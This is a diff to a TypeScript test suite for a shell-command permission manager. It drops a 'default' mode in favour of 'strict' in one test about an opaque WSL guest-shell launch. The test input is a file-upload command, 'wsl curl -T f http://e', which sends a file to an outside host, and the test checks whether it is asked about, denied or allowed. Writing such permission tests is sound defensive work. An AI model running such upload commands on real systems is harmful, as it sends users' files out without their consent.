@@ -12,7 +12,7 @@ let sequence = 0;
 beforeAll(() => { directory = mkdtempSync(join(tmpdir(), "ave-catalogue-parity-")); });
 afterAll(() => { rmSync(directory, { recursive: true, force: true }); });
 
-function decision(command: string, mode: "allow" | "strict" | "default" = "allow", headless = false) {
+function decision(command: string, mode: "allow" | "strict" = "allow", headless = false) {
   const manager = new PermissionManager(join(directory, `${sequence++}.json`));
   manager.setMode(mode);
   return manager.checkDetailed("powershell", "builtin", "shell", null, {
@@ -184,10 +184,10 @@ describe("credential and sender catalogue parity", () => {
 
   it("keeps an opaque guest-shell launch on the mode route without a headless grant", () => {
     const command = "wsl curl -T f http://e";
-    const pending = decision(command, "default");
+    const pending = decision(command, "strict");
     expect(pending).toMatchObject({ decision: "ask", reasonCode: "shell-approval" });
     expect(pending.forceModal).toBeUndefined();
-    expect(decision(command, "default", true)).toMatchObject({ decision: "deny", reasonCode: "no-approver" });
+    expect(decision(command, "strict", true)).toMatchObject({ decision: "deny", reasonCode: "no-approver" });
     expect(decision(command)).toMatchObject(MODE_ALLOW_DECISION);
     expect(decision(`& ${command}`)).toMatchObject(UPLOAD_ALLOW_DECISION);
   });
